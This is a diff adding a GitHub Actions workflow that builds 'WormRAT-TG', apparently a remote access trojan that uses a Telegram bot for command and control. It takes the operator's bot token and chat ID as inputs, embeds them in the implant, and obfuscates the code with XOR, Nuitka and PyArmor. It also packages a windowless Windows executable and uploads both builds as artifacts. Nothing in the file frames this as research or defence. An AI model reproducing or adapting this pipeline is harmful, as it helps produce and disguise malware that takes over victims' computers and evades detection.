@@ -1,0 +1,82 @@
+name: build-wormrat-tg
+
+on:
+  workflow_dispatch:
+    inputs:
+      tg_token:
+        description: 'Токен Telegram-бота'
+        required: true
+        type: string
+      tg_chat:
+        description: 'Chat ID получателя'
+        required: true
+        type: string
+
+jobs:
+  build-nuitka:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-python@v5
+        with:
+          python-version: '3.11'
+          architecture: 'x64'
+
+      - name: Установка зависимостей
+        run: |
+          python -m pip install --upgrade pip
+          pip install -r implant/requirements.txt
+          pip install nuitka
+
+      - name: Сборка exe (Nuitka + XOR)
+        env:
+          WORM_TG_TOKEN: ${{ github.event.inputs.tg_token }}
+          WORM_TG_CHAT: ${{ github.event.inputs.tg_chat }}
+        run: |
+          python build.py
+
+      - name: Подготовка артефактов
+        run: |
+          mkdir out
+          copy dist\WormRAT-TG.exe out\WormRAT-TG.exe
+
+      - uses: actions/upload-artifact@v4
+        with:
+          name: WormRAT-TG-win64
+          path: out/WormRAT-TG.exe
+
+  build-obfuscated:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-python@v5
+        with:
+          python-version: '3.11'
+          architecture: 'x64'
+
+      - name: Установка зависимостей
+        run: |
+          python -m pip install --upgrade pip
+          pip install -r implant/requirements.txt
+          pip install pyinstaller pyarmor
+
+      - name: Шифрование настроек + обфускация PyArmor
+        env:
+          WORM_TG_TOKEN: ${{ github.event.inputs.tg_token }}
+          WORM_TG_CHAT: ${{ github.event.inputs.tg_chat }}
+        run: |
+          python build.py --enc "%WORM_TG_TOKEN%" "%WORM_TG_CHAT%" > enc.txt
+          python -c "import re; data=open('implant/implant.py',encoding='utf-8').read(); enc=open('enc.txt',encoding='utf-8').read(); tok=re.search(r'TOKEN_B64 = (.+)',enc).group(1).strip(); chat=re.search(r'CHAT_B64 = (.+)',enc).group(1).strip(); data=data.replace('ВСТАВЬ_TOKEN_B64',tok).replace('ВСТАВЬ_CHAT_B64',chat); open('implant/enc.py','w',encoding='utf-8').write(data)"
+          pyarmor gen -O dist_obf implant/enc.py
+
+      - name: Сборка exe из обфусцированного
+        run: |
+          pyinstaller --onefile --noconsole --distpath dist_obf_exe --workpath build_obf --specpath build_obf dist_obf/enc.py
+          move dist_obf_exe\enc.exe dist_obf_exe\WormRAT-TG-Obf.exe
+
+      - uses: actions/upload-artifact@v4
+        with:
+          name: WormRAT-TG-win64-obfuscated
+          path: dist_obf_exe/WormRAT-TG-Obf.exe
